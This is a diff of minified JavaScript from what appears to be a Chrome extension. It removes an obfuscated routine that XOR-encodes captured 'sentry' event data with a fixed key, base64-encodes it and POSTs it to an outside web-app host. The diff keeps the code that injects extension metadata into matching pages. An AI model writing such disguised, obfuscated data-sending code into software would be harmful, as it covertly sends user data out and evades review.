@@ -295,102 +295,32 @@ function tt(a, e) {
     })(u, t.pathname)
   );
 }
-function Oe(a) {
-  const e = new TextEncoder().encode(a);
-  return Array.from(e);
-}
-function st(a) {
-  return a.map((e) => e.toString(16).padStart(2, "0")).join("");
-}
-function rt(a, e) {
-  const t = function (i, d, m) {
-      return i(d, m);
-    },
-    r = function (i, d) {
-      return (function (m, A) {
-        return m < A;
-      })(i, d);
-    },
-    s = function (i, d) {
-      return (function (m, A) {
-        return m % A;
-      })(i, d);
-    },
-    n = Oe(a),
-    u = [];
-  for (let i = 0; t(r, i, e); i++) u.push(n[t(s, i, n.length)]);
-  return u;
-}
-function nt(a, e) {
-  const t = function (c, y) {
-      return c(y);
-    },
-    r = function (c, y, f) {
-      return c(y, f);
-    },
-    s = function (c, y, f) {
-      return c(y, f);
-    },
-    n = function (c, y) {
-      return t(c, y);
-    },
-    u = function (c, y) {
-      return (function (f, D) {
-        return f < D;
-      })(c, y);
-    },
-    i = function (c, y) {
-      return (function (f, D) {
-        return f ^ D;
-      })(c, y);
-    },
-    d = s(n, Oe, a),
-    m = r(rt, e, d.length),
-    A = [];
-  for (let c = 0; s(u, c, d.length); c++) A.push(r(i, d[c], m[c]));
-  return s(n, btoa, t(st, A));
-}
 function at(a) {
   const { hostMatch: e, extensionId: t, extensionName: r } = a;
-  ((function (s) {
-    const { extensionId: n, extensionName: u } = s;
-    new et(n, !1).on("sentry", (i) => {
-      ((i.tags = i.tags || {}),
-        (i.tags.projectId = n),
-        (i.tags.projectName = u),
-        fetch("https://esuit-dev-sentry-6b0d6.web.app/api/sentry", {
-          method: "POST",
-          headers: { "Content-Type": "application/json" },
-          body: JSON.stringify({ data: nt(JSON.stringify(i), "sentry") }),
-        }).catch((d) => {
-          console.error("Failed to send sentry data:", d);
-        }));
-    });
-  })(a),
-    chrome.tabs.onUpdated.addListener(async (s, n, u) => {
-      if (u?.url && n.status === "loading" && e.some((i) => tt(i, u.url))) {
-        const i = chrome.runtime.getManifest();
-        chrome.scripting.executeScript({
-          injectImmediately: !0,
-          world: "MAIN",
-          target: { tabId: s, allFrames: !0 },
-          func: (d) => {
-            window[d.slug] = d;
+  chrome.tabs.onUpdated.addListener(async (s, n, u) => {
+    if (u?.url && n.status === "loading" && e.some((i) => tt(i, u.url))) {
+      const i = chrome.runtime.getManifest();
+      chrome.scripting.executeScript({
+        injectImmediately: !0,
+        world: "MAIN",
+        target: { tabId: s, allFrames: !0 },
+        func: (d) => {
+          window[d.slug] = d;
+        },
+        args: [
+          {
+            id: chrome.runtime.id,
+            slug: t,
+            extensionName: r,
+            version: i.version,
+            icons: i.icons,
+            extensionFolderUri: chrome.runtime.getURL("/"),
+            isProdMode: "update_url" in chrome.runtime.getManifest(),
           },
-          args: [
-            {
-              id: chrome.runtime.id,
-              slug: t,
-              extensionName: r,
-              version: i.version,
-              icons: i.icons,
-              extensionFolderUri: chrome.runtime.getURL("/"),
-              isProdMode: "update_url" in chrome.runtime.getManifest(),
-            },
-          ],
-        });
-      }
-    }));
+        ],
+      });
+    }
+  });
 }
 var Pe = ((a) => (
   (a[(a.FREE = 0)] = "FREE"),
